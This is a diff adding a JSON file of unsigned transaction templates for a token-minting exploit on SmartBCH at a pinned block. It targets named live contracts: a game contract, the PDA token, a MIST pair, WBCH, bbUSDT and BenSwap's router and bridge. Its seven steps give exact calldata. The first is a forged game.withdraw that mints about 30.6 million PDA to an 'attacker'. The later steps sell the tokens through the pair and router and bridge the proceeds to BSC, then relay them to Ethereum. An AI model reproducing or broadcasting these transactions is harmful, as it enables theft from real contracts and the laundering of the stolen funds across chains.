@@ -1,0 +1,89 @@
+{
+ "chain_id": 10000,
+ "pinned_block": 24664615,
+ "note": "Unsigned transaction templates for EX-321 at pinned block 24664615. Replace template attacker 0x1111... with your own address AND recompute the withdraw eventHash = keccak256(abi.encode(tokenId, attacker, seed=180303, amount)) (step 1 calldata below is only valid for 0x1111...). The guarded Foundry script BroadcastForgedWithdraw.s.sol computes this dynamically. Populate nonce/gas/fees from RPC; SmartBCH gas price ~0.1 gwei. No key in files.",
+ "contracts": {
+  "game": "0x549031e9bf4D7815da3b308Bb0B6C47D57772ba4",
+  "PDA": "0x288B6Ca2eFCF39C9B68052B0088A0cB3f3D3B5f2",
+  "MIST_PDA_WBCH_pair": "0xa993067343719C4e43dE972F3f86513478cbb3cD",
+  "WBCH": "0x3743eC0673453E5009310C727Ba4eaF7b3a1cc04",
+  "bbUSDT": "0xbbb3700F33fCb64437Dc28A7Beb6b21f5cC76FB9",
+  "BenSwapRouter": "0x0c1Cb50D5eEd1beA4b4dD62B6368C0CA63AbaC11",
+  "BenSwapBridge_smartBCH": "0xe35A42B384E7A2b26a6B2CE96BD1657572b601Ea"
+ },
+ "defaults": {
+  "seed": 180303,
+  "tokenId": 180304,
+  "amountWei": "30602837244708715014786636",
+  "fundMintWei": "3400315249412079446087404",
+  "eventHashTemplateFor0x1111": "0xddc45d6553fe6916b52522e46615924151e8c9123ce9aeb1c79087a9b80ab5f2",
+  "expectedWbchOutWei": "1970169961334560179",
+  "expectedBbUsdtOutWei": "46910597312302375508"
+ },
+ "transactions": [
+  {
+   "step": 1,
+   "name": "game.withdraw(attacker, 180304, amount, eventHash)",
+   "from": "<attacker address>",
+   "to": "0x549031e9bf4D7815da3b308Bb0B6C47D57772ba4",
+   "value": "0",
+   "gas": "~170000",
+   "data_template_for_0x1111": "0x4250a6f30000000000000000000000001111111111111111111111111111111111111111000000000000000000000000000000000000000000000000000000000002c050000000000000000000000000000000000000000000195067219961d04c1a0e4cddc45d6553fe6916b52522e46615924151e8c9123ce9aeb1c79087a9b80ab5f2",
+   "expected": "mints 30,602,837.244708715014786636 PDA to attacker and 3,400,315.249412079446087404 PDA to fund; PDA totalSupply reaches 50,550,000 exactly"
+  },
+  {
+   "step": 2,
+   "name": "PDA.transfer(MIST pair, amount)",
+   "from": "<attacker address>",
+   "to": "0x288B6Ca2eFCF39C9B68052B0088A0cB3f3D3B5f2",
+   "value": "0",
+   "data": "0xa9059cbb000000000000000000000000a993067343719c4e43de972f3f86513478cbb3cd000000000000000000000000000000000000000000195067219961d04c1a0e4c",
+   "expected": "PDA pair token balance increases by amount"
+  },
+  {
+   "step": 3,
+   "name": "MIST pair swap PDA->WBCH (0 WBCH out, 1970169961334560179 WBCH out)",
+   "from": "<attacker address>",
+   "to": "0xa993067343719C4e43dE972F3f86513478cbb3cD",
+   "value": "0",
+   "data": "0x022c0d9f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000001b577324347dd5b3000000000000000000000000111111111111111111111111111111111111111100000000000000000000000000000000000000000000000000000000000000800000000000000000000000000000000000000000000000000000000000000000",
+   "expected": "attacker receives 1.970169961334560179 WBCH"
+  },
+  {
+   "step": 4,
+   "name": "WBCH.approve(BenSwap router, wbchBal)",
+   "from": "<attacker address>",
+   "to": "0x3743eC0673453E5009310C727Ba4eaF7b3a1cc04",
+   "value": "0",
+   "data": "0x095ea7b30000000000000000000000000c1cb50d5eed1bea4b4dd62b6368c0ca63abac110000000000000000000000000000000000000000000000001b577324347dd5b3",
+   "expected": "allowance >= 1.970169961334560179 WBCH"
+  },
+  {
+   "step": 5,
+   "name": "BenSwap router swapExactTokensForTokens(WBCH->bbUSDT, minOut 45 bbUSDT)",
+   "from": "<attacker address>",
+   "to": "0x0c1Cb50D5eEd1beA4b4dD62B6368C0CA63AbaC11",
+   "value": "0",
+   "data": "0x38ed17390000000000000000000000000000000000000000000000001b577324347dd5b300000000000000000000000000000000000000000000000270801d946c94000000000000000000000000000000000000000000000000000000000000000000a0000000000000000000000000111111111111111111111111111111111111111100000000000000000000000000000000000000000000000000000000713fb30000000000000000000000000000000000000000000000000000000000000000020000000000000000000000003743ec0673453e5009310c727ba4eaf7b3a1cc04000000000000000000000000bbb3700f33fcb64437dc28a7beb6b21f5cc76fb9",
+   "expected": "attacker receives 46.910597312302375508 bbUSDT"
+  },
+  {
+   "step": 6,
+   "name": "bbUSDT.approve(BenSwap bridge, bbBal)",
+   "from": "<attacker address>",
+   "to": "0xbbb3700F33fCb64437Dc28A7Beb6b21f5cC76FB9",
+   "value": "0",
+   "data": "0x095ea7b3000000000000000000000000e35a42b384e7a2b26a6b2ce96bd1657572b601ea0000000000000000000000000000000000000000000000028b03ebb6692d6254",
+   "expected": "allowance >= 46.910597312302375508 bbUSDT"
+  },
+  {
+   "step": 7,
+   "name": "BenSwap bridge bridgeOut(bbUSDT, bbBal, 56) selector 0x5c5b9f8f",
+   "from": "<attacker address>",
+   "to": "0xe35A42B384E7A2b26a6B2CE96BD1657572b601Ea",
+   "value": "0",
+   "data": "0x5c5b9f8f000000000000000000000000bbb3700f33fcb64437dc28a7beb6b21f5cc76fb90000000000000000000000000000000000000000000000028b03ebb6692d62540000000000000000000000000000000000000000000000000000000000000038",
+   "expected": "bbUSDT burned from attacker; BridgeOut event emitted; claim 46.910597 USDT on BSC via BenSwap Manual Claim UI / watcher, then Relay USDT BSC->ETH (evidence/relay_quotes.json)"
+  }
+ ]
+}
